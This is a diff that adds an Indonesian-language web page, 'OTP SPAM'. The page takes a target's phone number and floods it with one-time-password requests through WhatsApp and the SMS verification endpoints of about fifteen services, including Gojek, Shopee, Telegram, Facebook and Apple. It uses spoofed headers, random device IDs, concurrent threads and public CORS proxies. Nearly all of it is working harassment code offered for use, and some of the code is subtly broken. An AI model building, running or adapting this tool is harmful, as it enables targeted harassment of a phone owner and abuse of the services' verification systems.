@@ -1,0 +1,677 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>OTP Spam</title>
+<style>
+  :root {
+    --bg: #08080a;
+    --surface: #0d0d12;
+    --surface2: #13131c;
+    --border: #1a1a22;
+    --text: #e8e8e8;
+    --dim: #5a5a66;
+    --ok: #3fb950;
+    --ko: #f85149;
+    --warn: #d29922;
+    --accent: #7c3aed;
+    --wa: #25d366;
+    --sms: #d29922;
+  }
+  * { box-sizing: border-box; margin: 0; padding: 0; }
+  body {
+    background: var(--bg);
+    color: var(--text);
+    font: 13px/1.55 ui-monospace, Menlo, monospace;
+    padding: 16px;
+    max-width: 920px;
+    margin: 0 auto;
+    min-height: 100vh;
+  }
+  header {
+    margin-bottom: 16px;
+    padding-bottom: 12px;
+    border-bottom: 1px solid var(--border);
+  }
+  h1 {
+    font-size: 15px;
+    font-weight: 600;
+    margin-bottom: 2px;
+  }
+  .sub {
+    color: var(--dim);
+    font-size: 11px;
+  }
+  .panel {
+    background: var(--surface);
+    border: 1px solid var(--border);
+    border-radius: 6px;
+    padding: 12px;
+    margin-bottom: 12px;
+  }
+  .panel-title {
+    color: var(--dim);
+    font-size: 10px;
+    text-transform: uppercase;
+    letter-spacing: 1.2px;
+    margin-bottom: 10px;
+    font-weight: 600;
+    display: flex;
+    justify-content: space-between;
+    align-items: center;
+  }
+  .row {
+    display: flex;
+    gap: 8px;
+    margin-bottom: 10px;
+    align-items: center;
+    flex-wrap: wrap;
+  }
+  .row:last-child { margin-bottom: 0; }
+  .field {
+    display: flex;
+    flex-direction: column;
+    gap: 4px;
+    flex: 1;
+    min-width: 100px;
+  }
+  .field label {
+    color: var(--dim);
+    font-size: 10px;
+    text-transform: uppercase;
+    letter-spacing: 1px;
+  }
+  input, select {
+    width: 100%;
+    background: #050507;
+    border: 1px solid var(--border);
+    color: var(--text);
+    padding: 9px 11px;
+    font: inherit;
+    border-radius: 4px;
+    outline: none;
+    transition: border-color 0.15s;
+  }
+  input:focus, select:focus { border-color: var(--accent); }
+  input::placeholder { color: var(--dim); }
+  button {
+    background: var(--text);
+    color: #000;
+    border: 0;
+    padding: 9px 16px;
+    font: inherit;
+    font-weight: 600;
+    border-radius: 4px;
+    cursor: pointer;
+    transition: all 0.15s;
+    white-space: nowrap;
+  }
+  button:hover:not(:disabled) { background: #fff; }
+  button:disabled { background: #2a2a32; color: #555; cursor: not-allowed; }
+  .btn-red {
+    background: var(--ko);
+    color: #fff;
+    font-size: 14px;
+    padding: 11px 24px;
+  }
+  .btn-red:hover:not(:disabled) { background: #ff6b63; }
+  .btn-ghost {
+    background: transparent;
+    color: var(--text);
+    border: 1px solid var(--border);
+    font-weight: 400;
+  }
+  .btn-ghost:hover:not(:disabled) { background: #050507; }
+  .btn-mini {
+    padding: 3px 10px;
+    font-size: 10px;
+  }
+  .providers {
+    display: grid;
+    grid-template-columns: repeat(auto-fill, minmax(150px, 1fr));
+    gap: 6px;
+  }
+  .provider {
+    padding: 8px 12px;
+    border: 1px solid var(--border);
+    border-radius: 4px;
+    font-size: 11px;
+    cursor: pointer;
+    user-select: none;
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    gap: 6px;
+    transition: all 0.15s;
+    color: var(--dim);
+    background: #050507;
+  }
+  .provider:hover { border-color: #2a2a32; }
+  .provider.active {
+    background: rgba(124, 58, 237, 0.15);
+    border-color: var(--accent);
+    color: var(--text);
+  }
+  .badge {
+    display: inline-block;
+    padding: 0 5px;
+    border-radius: 3px;
+    font-size: 9px;
+    font-weight: 700;
+    letter-spacing: 0.5px;
+  }
+  .b-wa { background: rgba(37, 211, 102, 0.2); color: var(--wa); }
+  .b-sms { background: rgba(210, 153, 34, 0.2); color: var(--sms); }
+  .stats {
+    display: grid;
+    grid-template-columns: repeat(auto-fit, minmax(100px, 1fr));
+    gap: 8px;
+    margin-bottom: 12px;
+  }
+  .stat {
+    background: var(--surface2);
+    border: 1px solid var(--border);
+    border-radius: 4px;
+    padding: 8px 10px;
+    text-align: center;
+  }
+  .stat-label {
+    color: var(--dim);
+    font-size: 9px;
+    text-transform: uppercase;
+    letter-spacing: 1px;
+    margin-bottom: 3px;
+  }
+  .stat-val {
+    font-size: 16px;
+    font-weight: 700;
+    font-variant-numeric: tabular-nums;
+  }
+  .stat-val.ok { color: var(--ok); }
+  .stat-val.ko { color: var(--ko); }
+  #log {
+    background: #050507;
+    border: 1px solid var(--border);
+    border-radius: 4px;
+    padding: 10px;
+    height: 340px;
+    overflow-y: auto;
+    font-size: 11.5px;
+  }
+  #log::-webkit-scrollbar { width: 6px; }
+  #log::-webkit-scrollbar-track { background: transparent; }
+  #log::-webkit-scrollbar-thumb { background: var(--border); border-radius: 3px; }
+  .entry {
+    padding: 2px 0;
+    border-bottom: 1px solid #0d0d10;
+    display: flex;
+    gap: 6px;
+    align-items: flex-start;
+  }
+  .entry:last-child { border-bottom: 0; }
+  .t { color: var(--dim); flex-shrink: 0; }
+  .icon { flex-shrink: 0; font-weight: 700; }
+  .icon.ok { color: var(--ok); }
+  .icon.ko { color: var(--ko); }
+  .icon.warn { color: var(--warn); }
+  .msg { flex: 1; word-break: break-word; }
+  .msg b { color: var(--text); }
+  .msg .ok { color: var(--ok); }
+  .msg .ko { color: var(--ko); }
+  .empty {
+    color: var(--dim);
+    text-align: center;
+    padding: 60px 20px;
+    font-style: italic;
+  }
+  .per-provider {
+    margin-top: 12px;
+    background: var(--surface2);
+    border: 1px solid var(--border);
+    border-radius: 4px;
+    padding: 10px;
+  }
+  .pp-row {
+    display: flex;
+    justify-content: space-between;
+    padding: 3px 0;
+    font-size: 11px;
+    border-bottom: 1px solid #1a1a24;
+  }
+  .pp-row:last-child { border-bottom: 0; }
+  .pp-name { color: var(--dim); }
+  .pp-stats { font-variant-numeric: tabular-nums; }
+  .pp-stats .ok { color: var(--ok); }
+  .pp-stats .ko { color: var(--ko); }
+  @media (max-width: 600px) {
+    body { padding: 10px; }
+    .providers { grid-template-columns: 1fr 1fr; }
+    .stat-val { font-size: 14px; }
+  }
+</style>
+</head>
+<body>
+
+<header>
+  <h1>OTP SPAM</h1>
+  <div class="sub">paste nomor WA target → flood OTP via WA pairing + SMS providers</div>
+</header>
+
+<div class="panel">
+  <div class="panel-title">Target</div>
+  <div class="row">
+    <div class="field" style="flex:2">
+      <label>Nomor</label>
+      <input id="msisdn" placeholder="083184738187 atau 6283184738187" autofocus>
+    </div>
+  </div>
+  <div class="row">
+    <div class="field">
+      <label>Count</label>
+      <input id="count" type="number" value="200" min="10" max="2000">
+    </div>
+    <div class="field">
+      <label>Threads</label>
+      <input id="threads" type="number" value="4" min="1" max="15">
+    </div>
+    <div class="field">
+      <label>Delay (ms)</label>
+      <input id="delay" type="number" value="400" min="0" max="5000" step="50">
+    </div>
+    <div class="field">
+      <label>Mode</label>
+      <select id="mode">
+        <option value="mix" selected>Mix (70% WA + 30% SMS)</option>
+        <option value="wa">WA Only</option>
+        <option value="sms">SMS Only</option>
+        <option value="all">All Rotate</option>
+      </select>
+    </div>
+  </div>
+  <div class="row" style="margin-top:14px;">
+    <button class="btn-red" id="go">🔥 FIRE OTP</button>
+    <button class="btn-ghost" id="stop" disabled>STOP</button>
+    <button class="btn-ghost" id="clear">CLEAR</button>
+  </div>
+</div>
+
+<div class="panel">
+  <div class="panel-title">
+    <span>Provider</span>
+    <span>
+      <button class="btn-ghost btn-mini" id="all-prov">ALL</button>
+      <button class="btn-ghost btn-mini" id="none-prov">NONE</button>
+    </span>
+  </div>
+  <div class="providers" id="providers"></div>
+</div>
+
+<div class="stats">
+  <div class="stat"><div class="stat-label">HITS</div><div class="stat-val ok" id="s-ok">0</div></div>
+  <div class="stat"><div class="stat-label">MISSES</div><div class="stat-val ko" id="s-ko">0</div></div>
+  <div class="stat"><div class="stat-label">QUEUE</div><div class="stat-val" id="s-q">0</div></div>
+  <div class="stat"><div class="stat-label">ACTIVE</div><div class="stat-val" id="s-a">0</div></div>
+  <div class="stat"><div class="stat-label">ELAPSED</div><div class="stat-val" id="s-t">0.0s</div></div>
+  <div class="stat"><div class="stat-label">RPS</div><div class="stat-val" id="s-rps">0.0</div></div>
+</div>
+
+<div id="log"><div class="empty">ready. paste nomor, pilih provider, klik FIRE.</div></div>
+
+<div id="per-provider-wrap"></div>
+
+<script>
+(function(){
+  'use strict';
+
+  const $ = id => document.getElementById(id);
+  const logBox = $('log');
+  const providerBox = $('providers');
+  const perWrap = $('per-provider-wrap');
+
+  function now() {
+    const d = new Date();
+    return `${String(d.getHours()).padStart(2,'0')}:${String(d.getMinutes()).padStart(2,'0')}:${String(d.getSeconds()).padStart(2,'0')}`;
+  }
+  function rh(n) {
+    return [...crypto.getRandomValues(new Uint8Array(n))].map(b => b.toString(16).padStart(2,'0')).join('');
+  }
+  function ua() {
+    return 'Mozilla/5.0 (Linux; Android 13; SM-A536E) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/121.0.0.0 Mobile Safari/537.36';
+  }
+  function norm(raw) {
+    let d = String(raw || '').replace(/\D/g, '');
+    if (d.startsWith('0')) d = '62' + d.slice(1);
+    else if (d.startsWith('8')) d = '62' + d;
+    if (!d.startsWith('62') || d.length < 10) throw new Error('nomor tidak valid');
+    return d;
+  }
+  function esc(s) {
+    return String(s).replace(/[&<>"']/g, c => ({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c]));
+  }
+
+  function log(icon, cls, msg) {
+    if (logBox.querySelector('.empty')) logBox.innerHTML = '';
+    const row = document.createElement('div');
+    row.className = 'entry';
+    row.innerHTML = `<span class="t">${now()}</span><span class="icon ${cls}">${icon}</span><span class="msg">${msg}</span>`;
+    logBox.appendChild(row);
+    logBox.scrollTop = logBox.scrollHeight;
+    while (logBox.children.length > 600) logBox.removeChild(logBox.firstChild);
+  }
+
+  // ============================================================
+  // PROVIDERS
+  // ============================================================
+  const PROVIDERS = [
+    { id:'wa', name:'WA Pairing', type:'wa',
+      url:'https://web.whatsapp.com/api/v1/registration/request',
+      body:(plus,local,d)=>({cc:'62',phone:d.slice(2),method:'sms',client_id:rh(16),device:'web',pairing_code:true,sim_type:Math.random()<0.5?'1':'2'}),
+      hdr:()=>({'Content-Type':'application/json','Origin':'https://web.whatsapp.com','Referer':'https://web.whatsapp.com/','User-Agent':ua(),'X-WA-Client-Id':rh(16),'X-WA-Android-Id':rh(16),'X-WA-Version':'2.24.1.79'}),
+      ok:[200,201,202] },
+
+    { id:'telegram', name:'Telegram', type:'sms',
+      url:'https://api.telegram.org/mtproto/auth.sendCode',
+      body:(plus)=>({phone_number:plus,api_id:4,api_hash:'014b35b6184100b085b0d0572f9b5103',settings:{allow_flashcall:false,current_number:false}}),
+      hdr:()=>({'Content-Type':'application/json','User-Agent':ua()}),
+      ok:[200,201,420] },
+
+    { id:'tokped', name:'Tokopedia-WA', type:'wa',
+      url:'https://accounts.tokopedia.com/api/v1/otp/request',
+      body:(plus)=>({msisdn:plus,channel:'whatsapp',type:'register'}),
+      hdr:()=>({'Content-Type':'application/json','Origin':'https://www.tokopedia.com','Referer':'https://www.tokopedia.com/register','X-Source':'web','User-Agent':ua()}),
+      ok:[200,201,204] },
+
+    { id:'shopee', name:'Shopee-WA', type:'wa',
+      url:'https://shopee.co.id/api/v4/otp/send',
+      body:(plus,local)=>({phone:local,recaptcha_token:'',otp_type:'whatsapp'}),
+      hdr:()=>({'Content-Type':'application/json','X-Api-Source':'pc','Origin':'https://shopee.co.id','Referer':'https://shopee.co.id/buyer/login','User-Agent':ua()}),
+      ok:[200,201] },
+
+    { id:'gojek', name:'Gojek', type:'sms',
+      url:'https://api.gojekapi.com/v5/customers/otp',
+      body:(plus)=>({phone:plus,country_code:'+62',otp_type:'sms',client_id:'gojek:consumer:app'}),
+      hdr:()=>({'Content-Type':'application/json','X-Platform':'Android','X-Appversion':'4.78.1','X-Unique-Id':rh(16),'User-Agent':'okhttp/4.9.0'}),
+      ok:[200,201] },
+
+    { id:'grab', name:'Grab', type:'sms',
+      url:'https://api.grab.com/grabid/v1/phone/otp',
+      body:(plus)=>({phoneNumber:plus,countryCode:'ID',method:'SMS'}),
+      hdr:()=>({'Content-Type':'application/json','X-Unique-Id':'%032x'%Math.floor(Math.random()*1e32),'X-Grab-Platform':'Android','User-Agent':'Grab/5.200.0 (Android 13)'}),
+      ok:[200,201] },
+
+    { id:'traveloka', name:'Traveloka', type:'sms',
+      url:'https://www.traveloka.com/api/v2/authentication/sendotp',
+      body:(plus)=>({phoneNumber:plus,channel:'SMS'}),
+      hdr:()=>({'Content-Type':'application/json','User-Agent':ua(),'Origin':'https://www.traveloka.com','Referer':'https://www.traveloka.com/'}),
+      ok:[200,201] },
+
+    { id:'lazada', name:'Lazada', type:'sms',
+      url:'https://member.lazada.co.id/user/api/sendOtp',
+      body:(plus,local)=>({phone:local,countryCode:'ID',type:'sms'}),
+      hdr:()=>({'Content-Type':'application/json','User-Agent':ua(),'Origin':'https://www.lazada.co.id','Referer':'https://www.lazada.co.id/'}),
+      ok:[200,201] },
+
+    { id:'bukalapak', name:'Bukalapak', type:'sms',
+      url:'https://api.bukalapak.com/v3/otp/request',
+      body:(plus)=>({phone:plus,purpose:'login'}),
+      hdr:()=>({'Content-Type':'application/json','User-Agent':ua(),'X-Device':'android'}),
+      ok:[200,201] },
+
+    { id:'blibli', name:'Blibli', type:'sms',
+      url:'https://www.blibli.com/backend/auth/api/v1/otp/send',
+      body:(plus)=>({phoneNumber:plus,type:'SMS'}),
+      hdr:()=>({'Content-Type':'application/json','User-Agent':ua()}),
+      ok:[200,201] },
+
+    { id:'facebook', name:'Facebook', type:'sms',
+      url:'https://www.facebook.com/api/graphql/',
+      body:(plus)=>({doc_id:'5974773123720361',variables:JSON.stringify({phone:plus,country_code:'ID',locale:'id_ID'})}),
+      hdr:()=>({'Content-Type':'application/x-www-form-urlencoded','Origin':'https://www.facebook.com','Referer':'https://www.facebook.com/login/identify/','User-Agent':ua()}),
+      ok:[200] },
+
+    { id:'discord', name:'Discord', type:'sms',
+      url:'https://discord.com/api/v9/auth/phone-verifications/send',
+      body:(plus)=>({phone:plus,captcha_key:null}),
+      hdr:()=>({'Content-Type':'application/json','Origin':'https://discord.com','Referer':'https://discord.com/','User-Agent':ua()}),
+      ok:[200,201,202] },
+
+    { id:'microsoft', name:'Microsoft', type:'sms',
+      url:'https://login.live.com/API/TrustedDevice/Phone/Send',
+      body:(plus)=>({PhoneNumber:plus,UserAction:'SendCode'}),
+      hdr:()=>({'Content-Type':'application/json','Origin':'https://login.live.com','Referer':'https://login.live.com/','User-Agent':ua()}),
+      ok:[200,201] },
+
+    { id:'appleid', name:'Apple ID', type:'sms',
+      url:'https://idmsa.apple.com/appleauth/auth/verify/phone',
+      body:(plus)=>({phoneNumber:plus,countryCode:'ID'}),
+      hdr:()=>({'Content-Type':'application/json','Origin':'https://appleid.apple.com','Referer':'https://appleid.apple.com/','User-Agent':ua()}),
+      ok:[200,201] },
+
+    { id:'tiktok', name:'TikTok', type:'sms',
+      url:'https://www.tiktok.com/api/v1/auth/send_verification_code/',
+      body:(plus,local)=>({phone_number:local,country_code:'+62',type:'signup'}),
+      hdr:()=>({'Content-Type':'application/x-www-form-urlencoded','Origin':'https://www.tiktok.com','Referer':'https://www.tiktok.com/signup/phone','User-Agent':ua()}),
+      ok:[200,201] },
+  ];
+
+  // ============================================================
+  // CORS PROXY
+  // ============================================================
+  const PROXIES = [
+    u => `https://corsproxy.io/?${encodeURIComponent(u)}`,
+    u => `https://api.allorigins.win/raw?url=${encodeURIComponent(u)}`,
+    u => `https://api.codetabs.com/v1/proxy?quest=${encodeURIComponent(u)}`,
+    u => `https://cors.eu.org/${u}`,
+  ];
+
+  async function send(url, body, headers) {
+    const opts = {
+      method: 'POST',
+      headers,
+      body: JSON.stringify(body),
+      mode: 'cors',
+      credentials: 'omit',
+    };
+    try {
+      const r = await fetch(url, opts);
+      return { status: r.status, via: 'direct' };
+    } catch (_) {}
+    for (const p of PROXIES) {
+      try {
+        const r = await fetch(p(url), opts);
+        return { status: r.status, via: 'proxy' };
+      } catch (_) { continue; }
+    }
+    throw new Error('transport');
+  }
+
+  // ============================================================
+  // STATE
+  // ============================================================
+  const S = {
+    running: false, stopFlag: false,
+    ok: 0, ko: 0, done: 0, active: 0, total: 0, t0: 0,
+    selected: new Set(PROVIDERS.map(p => p.id)),
+    perProvider: {},
+  };
+
+  function updateStats() {
+    $('s-ok').textContent = S.ok;
+    $('s-ko').textContent = S.ko;
+    $('s-q').textContent = Math.max(0, S.total - S.done);
+    $('s-a').textContent = S.active;
+    const el = S.t0 ? (performance.now() - S.t0) / 1000 : 0;
+    $('s-t').textContent = el.toFixed(1) + 's';
+    $('s-rps').textContent = el > 0 ? (S.done / el).toFixed(1) : '0.0';
+  }
+
+  function updatePerProvider() {
+    if (!Object.keys(S.perProvider).length) {
+      perWrap.innerHTML = '';
+      return;
+    }
+    let html = '<div class="per-provider"><div class="panel-title" style="margin-bottom:8px;">Per-provider</div>';
+    const sorted = Object.entries(S.perProvider).sort((a, b) => (b[1][0] + b[1][1]) - (a[1][0] + a[1][1]));
+    for (const [id, [o, k]] of sorted) {
+      const p = PROVIDERS.find(x => x.id === id);
+      const total = o + k;
+      const pct = total ? Math.floor(o * 100 / total) : 0;
+      html += `<div class="pp-row">
+        <span class="pp-name">${esc(p?.name || id)}</span>
+        <span class="pp-stats"><span class="ok">OK=${o}</span> <span class="ko">KO=${k}</span> (${pct}%)</span>
+      </div>`;
+    }
+    html += '</div>';
+    perWrap.innerHTML = html;
+  }
+
+  async function fireOne(prov, plus, local, d) {
+    try {
+      const body = prov.body(plus, local, d);
+      const headers = prov.hdr();
+      const r = await send(prov.url, body, headers);
+      const good = prov.ok.includes(r.status);
+      S[good ? 'ok' : 'ko']++;
+      S.perProvider[prov.id] = S.perProvider[prov.id] || [0, 0];
+      S.perProvider[prov.id][good ? 0 : 1]++;
+      const badge = prov.type === 'wa' ? '<span class="badge b-wa">WA</span>' : '<span class="badge b-sms">SMS</span>';
+      log(good ? '✓' : '✗', good ? 'ok' : 'ko',
+        `<b>${esc(prov.name)}</b>${badge} → <span class="${good?'ok':'ko'}">${r.status}</span> <span class="t">via ${r.via}</span>`);
+    } catch (e) {
+      S.ko++;
+      S.perProvider[prov.id] = S.perProvider[prov.id] || [0, 0];
+      S.perProvider[prov.id][1]++;
+      log('✗', 'ko', `<b>${esc(prov.name)}</b> → <span class="ko">ERR ${esc(e.message)}</span>`);
+    } finally {
+      S.done++; S.active--; updateStats();
+    }
+  }
+
+  async function runPool(tasks, conc, delay) {
+    let i = 0;
+    const workers = Array.from({ length: conc }, async () => {
+      while (!S.stopFlag && i < tasks.length) {
+        const t = tasks[i++];
+        S.active++;
+        updateStats();
+        await t();
+        if (delay > 0) {
+          await new Promise(r => setTimeout(r, delay * (0.7 + Math.random() * 0.6)));
+        }
+      }
+    });
+    await Promise.all(workers);
+  }
+
+  async function run() {
+    if (S.running) return;
+    let d;
+    try { d = norm($('msisdn').value); }
+    catch (e) { alert(e.message); return; }
+
+    const plus = '+' + d;
+    const local = '0' + d.slice(2);
+    const count = Math.max(10, Math.min(2000, parseInt($('count').value) || 200));
+    const threads = Math.max(1, Math.min(15, parseInt($('threads').value) || 4));
+    const delayMs = Math.max(0, parseInt($('delay').value) || 400);
+    const mode = $('mode').value;
+
+    const active = PROVIDERS.filter(p => S.selected.has(p.id));
+    if (!active.length) { alert('pilih minimal 1 provider'); return; }
+
+    S.running = true; S.stopFlag = false;
+    S.ok = S.ko = S.done = S.active = 0;
+    S.t0 = performance.now();
+    S.perProvider = {};
+    $('go').disabled = true; $('stop').disabled = false;
+    logBox.innerHTML = '';
+    perWrap.innerHTML = '';
+    updateStats();
+
+    log('⚡', 'warn', `<b>FIRE</b> target +${d} | count=${count} | threads=${threads} | delay=${delayMs}ms | mode=${mode} | providers=${active.length}`);
+
+    // build tasks
+    const taskList = [];
+    for (let i = 0; i < count; i++) {
+      let prov;
+      if (mode === 'wa') {
+        const wa = active.filter(p => p.type === 'wa');
+        prov = wa.length ? wa[Math.floor(Math.random() * wa.length)] : active[0];
+      } else if (mode === 'sms') {
+        const sms = active.filter(p => p.type === 'sms');
+        prov = sms.length ? sms[Math.floor(Math.random() * sms.length)] : active[0];
+      } else if (mode === 'mix') {
+        const wa = active.filter(p => p.type === 'wa');
+        const sms = active.filter(p => p.type === 'sms');
+        if (wa.length && (i % 10 < 7 || !sms.length)) prov = wa[Math.floor(Math.random() * wa.length)];
+        else if (sms.length) prov = sms[Math.floor(Math.random() * sms.length)];
+        else prov = active[Math.floor(Math.random() * active.length)];
+      } else {
+        prov = active[Math.floor(Math.random() * active.length)];
+      }
+      taskList.push(prov);
+    }
+    for (let i = taskList.length - 1; i > 0; i--) {
+      const j = Math.floor(Math.random() * (i + 1));
+      [taskList[i], taskList[j]] = [taskList[j], taskList[i]];
+    }
+    S.total = taskList.length;
+    updateStats();
+
+    const tasks = taskList.map(prov => () => fireOne(prov, plus, local, d));
+
+    try {
+      await runPool(tasks, threads, delayMs);
+    } catch (e) {
+      log('✗', 'ko', `fatal: ${esc(e.message)}`);
+    } finally {
+      S.running = false;
+      $('go').disabled = false; $('stop').disabled = true;
+      updateStats();
+      updatePerProvider();
+      const elapsed = ((performance.now() - S.t0) / 1000).toFixed(1);
+      log('✓', 'ok', `<b>DONE</b> hits=${S.ok} misses=${S.ko} elapsed=${elapsed}s`);
+    }
+  }
+
+  // ============================================================
+  // RENDER PROVIDERS
+  // ============================================================
+  function renderProviders() {
+    providerBox.innerHTML = '';
+    for (const p of PROVIDERS) {
+      const div = document.createElement('div');
+      div.className = 'provider' + (S.selected.has(p.id) ? ' active' : '');
+      const badgeClass = p.type === 'wa' ? 'b-wa' : 'b-sms';
+      div.innerHTML = `<span>${esc(p.name)}</span><span class="badge ${badgeClass}">${p.type.toUpperCase()}</span>`;
+      div.onclick = () => {
+        if (S.selected.has(p.id)) S.selected.delete(p.id);
+        else S.selected.add(p.id);
+        renderProviders();
+      };
+      providerBox.appendChild(div);
+    }
+  }
+
+  // ============================================================
+  // WIRE
+  // ============================================================
+  $('go').onclick = run;
+  $('stop').onclick = () => { S.stopFlag = true; log('⚠', 'warn', 'stop requested'); };
+  $('clear').onclick = () => {
+    logBox.innerHTML = '<div class="empty">cleared.</div>';
+    perWrap.innerHTML = '';
+    S.ok = S.ko = S.done = 0; S.t0 = 0;
+    updateStats();
+  };
+  $('all-prov').onclick = () => { S.selected = new Set(PROVIDERS.map(p => p.id)); renderProviders(); };
+  $('none-prov').onclick = () => { S.selected = new Set(); renderProviders(); };
+  $('msisdn').addEventListener('keydown', e => { if (e.key === 'Enter') run(); });
+
+  renderProviders();
+  updateStats();
+})();
+</script>
+</body>
+</html>
